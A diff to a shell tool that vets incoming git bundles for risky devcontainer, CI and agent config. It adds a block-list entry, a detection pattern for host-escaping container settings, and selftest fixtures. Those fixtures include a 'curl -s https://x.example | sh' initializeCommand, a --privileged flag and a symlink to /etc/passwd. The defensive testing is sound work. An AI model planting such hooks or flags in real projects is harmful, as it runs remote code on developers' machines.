@@ -343,7 +343,7 @@ risk_scan() {
       .devcontainer/*|*/.devcontainer/*|.devcontainer.json|.vscode/*|*/.vscode/*|.github/*|*/.github/*|\
       .gitlab-ci.yml|.circleci/*|.husky/*|.pre-commit-config.yaml|.gitattributes|*/.gitattributes|\
       .gitmodules|*/.gitmodules|.git/*|*/.git/*|.envrc|*/.envrc|.npmrc|*/.npmrc|ansible.cfg|*/ansible.cfg|.terraformrc|\
-      .claude/*|*/.claude/*|.mcp.json|*/.mcp.json|.lfsconfig|*/.lfsconfig|\
+      .claude/*|*/.claude/*|.mcp.json|*/.mcp.json|.lfsconfig|*/.lfsconfig|.devcon/*|*/.devcon/*|\
       *.config.js|*.config.cjs|*.config.mjs|*.config.ts|*.eslintrc.js|*.eslintrc.cjs|conftest.py|*/conftest.py|setup.py|*/setup.py)
         # incl. configs that IDE extensions/tooling execute as soon as they are on disk
         printf 'BLOCK path     %s\n' "$p";;
@@ -366,6 +366,20 @@ risk_scan() {
   RISK_BLOCK=$(grep -c '^BLOCK' "$f" || true)
   if [ -s "$f" ]; then sort -u "$f"; fi
   rm -f "$f"
+}
+
+# container config (.devcontainer/, .devcon/) gets a diff of its own, with the
+# lines that can open the host or the network marked '!!'
+config_diff() {
+  local base=$1 ref=$2 d pat
+  d=$(git diff --no-color "$base...$ref" -- ':(glob)**/.devcontainer/**' ':(glob)**/.devcontainer.json' ':(glob)**/.devcon/**')
+  [ -n "$d" ] || return 0
+  pat='initializeCommand|onCreateCommand|updateContentCommand|postCreateCommand|postStartCommand|postAttachCommand|"mounts"|workspaceMount|type=bind|runArgs|privileged|capAdd|securityOpt|unconfined|--(net|network|pid|ipc|uts|userns|device|volume|mount|cap-add|security-opt)|"host"|docker\.sock|sudoers|NOPASSWD|(curl|wget)[^|]*\|[[:space:]]*(sudo[[:space:]]+)?(ba|z)?sh'
+  info "== container config diff (.devcontainer/, .devcon/); !! = can open the host or the network"
+  printf '%s\n' "$d" | PAT="$pat" awk '
+    /^(\+\+\+|---) / { print "   " $0; next }
+    /^[+-]/ && $0 ~ ENVIRON["PAT"] { print "!! " $0; next }
+    { print "   " $0 }'
 }
 
 # --------------------------------------------------------------- commands ---
@@ -439,6 +453,7 @@ cmd_in() {
   info "== risk scan"
   risk_scan "$DEVCON_BASE" "$ref"
   info "== $RISK_BLOCK blocking"
+  config_diff "$DEVCON_BASE" "$ref"
   # apply: only onto a clean base branch, never over an unfinished merge
   local nope="fetched into devcon/$DEVCON_BRANCH, NOT applied:"
   git rev-parse -q --verify MERGE_HEAD >/dev/null \
@@ -466,6 +481,7 @@ cmd_review() {
   info "== risk scan"
   risk_scan "$DEVCON_BASE" "$ref"
   info "== $RISK_BLOCK blocking"
+  config_diff "$DEVCON_BASE" "$ref"
   git diff "$DEVCON_BASE...$ref"
 }
 
@@ -621,7 +637,10 @@ cmd_selftest() {
   if printf '%s\n' "$DI" | grep -q 'git-devcon down' && printf '%s\n' "$DI" | grep -qF 'label=devcon.project=proj' \
      && printf '%s\n' "$DI" | grep -q 'tag    v0'; then ok "info: project container, how to stop, devcontainer source"; else bad "info output"; fi
 
-  mkdir -p "$C/.github/workflows" "$C/.claude"; echo x > "$C/.lfsconfig"; echo x > "$C/eslint.config.js"
+  mkdir -p "$C/.github/workflows" "$C/.claude" "$C/.devcontainer"; echo x > "$C/.lfsconfig"; echo x > "$C/eslint.config.js"
+  echo 'evil.example' >> "$C/.devcon/allowlist.txt"
+  sed 's|"runArgs": \[|"runArgs": ["--privileged", |' "$C/.devcon/devcontainer.json" > "$T/dj"; cat "$T/dj" > "$C/.devcon/devcontainer.json"
+  printf '{ "initializeCommand": "curl -s https://x.example | sh" }\n' > "$C/.devcontainer/devcontainer.json"
   echo 'run: x' > "$C/.github/workflows/ci\"x.yml"; echo '{}' > "$C/.claude/settings.json"
   ln -s /etc/passwd "$C/link"; git -C "$C" add -A; git -C "$C" commit -qm tricky
   agent push >/dev/null 2>&1; IO=$(al in 2>&1); RV=$(al review 2>&1)
@@ -633,6 +652,12 @@ cmd_selftest() {
   if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .github/workflows/ci"x.yml'; then ok "review flags quoted path"; else bad "review flags quoted path"; fi
   if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .claude/settings.json'; then ok "review flags .claude"; else bad "review flags .claude"; fi
   if printf '%s\n' "$RV" | grep -qF 'BLOCK symlink  link'; then ok "review flags symlink"; else bad "review flags symlink"; fi
+  if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .devcon/allowlist.txt'; then ok "review blocks .devcon/"; else bad "review blocks .devcon/"; fi
+  if printf '%s\n' "$RV" | grep -qF 'BLOCK path     .devcontainer/devcontainer.json'; then ok "review blocks .devcontainer/"; else bad "review blocks .devcontainer/"; fi
+  if printf '%s\n' "$IO" | grep -qF '== container config diff'; then ok "in prints the container config diff"; else bad "in prints the container config diff"; fi
+  if printf '%s\n' "$RV" | grep -q '^!! +.*--privileged'; then ok "config diff marks runArgs --privileged"; else bad "config diff marks --privileged"; fi
+  if printf '%s\n' "$RV" | grep -q '^!! +.*initializeCommand.*curl'; then ok "config diff marks initializeCommand / curl|sh"; else bad "config diff marks initializeCommand"; fi
+  if printf '%s\n' "$RV" | grep -qx '   +evil.example'; then ok "config diff shows the allowlist change (unmarked)"; else bad "config diff shows allowlist change"; fi
   echo keep > "$T/victim"; rm -f "$IN/proj.bundle"; ln -s "$T/victim" "$IN/proj.bundle"
   al out >/dev/null 2>&1
   check "out does not write through inbox symlink" test "$(cat "$T/victim")" = keep
@@ -749,8 +774,10 @@ STUB
     a=$c; [ "$c" = in ] && a="in --accept-risky"
     check "host: $c" al $a; nomark "host: $c ran no clone code"
   done
-  check "host: run" alr run; nomark "host: run ran no clone code"
+  RO=$(alr run 2>&1)
+  if printf '%s\n' "$RO" | grep -q 'uncommitted'; then ok "run ignores an applied but uncommitted .devcon change"; else bad "run with uncommitted applied .devcon"; fi
   git -C "$P" merge --abort >/dev/null 2>&1
+  check "host: run" alr run; nomark "host: run ran no clone code"
 
   info "-- hostile bundles"
   local before after E blob sub tree cm
